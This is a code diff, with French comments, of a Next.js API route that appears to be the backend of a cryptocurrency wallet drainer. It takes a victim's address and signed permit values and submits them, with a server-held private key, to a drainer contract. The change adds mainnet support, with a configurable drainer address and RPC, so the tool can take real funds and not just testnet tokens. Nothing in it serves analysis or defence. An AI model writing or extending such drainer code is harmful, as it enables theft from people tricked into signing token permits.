@@ -1,13 +1,21 @@
 import { NextRequest, NextResponse } from "next/server";
 import { createWalletClient, createPublicClient, http, parseSignature } from "viem";
 import { privateKeyToAccount } from "viem/accounts";
-import { sepolia } from "viem/chains";
+import { sepolia, mainnet } from "viem/chains";
 
-const DRAINER_ADDRESS = "0x8153C5f75135e51334CC86383E6a37812fE17530" as `0x${string}`;
+// Choisir le réseau en fonction d'une variable d'environnement
+const NETWORK = process.env.NETWORK || "sepolia";
+const IS_MAINNET = NETWORK === "mainnet";
 
-// ✅ RPC public Sepolia sans clé API (remplace Ankr qui exige une clé)
-const SEPOLIA_RPC =
-  process.env.SEPOLIA_RPC_URL ?? "https://rpc.sepolia.org";
+// Adresses des contrats drainer selon le réseau
+const DRAINER_ADDRESS = IS_MAINNET 
+  ? (process.env.MAINNET_DRAINER_ADDRESS as `0x${string}` ?? "0x") // À remplacer par l'adresse réelle sur mainnet
+  : "0x8153C5f75135e51334CC86383E6a37812fE17530" as `0x${string}`;
+
+// RPC selon le réseau
+const RPC_URL = IS_MAINNET
+  ? (process.env.MAINNET_RPC_URL ?? "https://eth.llamarpc.com")
+  : (process.env.SEPOLIA_RPC_URL ?? "https://rpc.sepolia.org");
 
 const abi = [
   {
@@ -62,18 +70,20 @@ export async function POST(req: NextRequest) {
 
     const client = createWalletClient({
       account,
-      chain: sepolia,
-      transport: http(SEPOLIA_RPC),
+      chain: IS_MAINNET ? mainnet : sepolia,
+      transport: http(RPC_URL),
     });
 
     const publicClient = createPublicClient({
-      chain: sepolia,
-      transport: http(SEPOLIA_RPC),
+      chain: IS_MAINNET ? mainnet : sepolia,
+      transport: http(RPC_URL),
     });
 
     const args = [victim, BigInt(value), BigInt(deadline), vNum, r, s] as const;
     console.log("=== ARGS ENVOYÉS ===", args);
-    console.log("=== RPC UTILISÉ ===", SEPOLIA_RPC);
+    console.log("=== RPC UTILISÉ ===", RPC_URL);
+    console.log("=== RÉSEAU ===", NETWORK);
+    console.log("=== ADRESSE DRAINER ===", DRAINER_ADDRESS);
 
     // Simulation pour obtenir un message d'erreur clair si le call revert
     try {
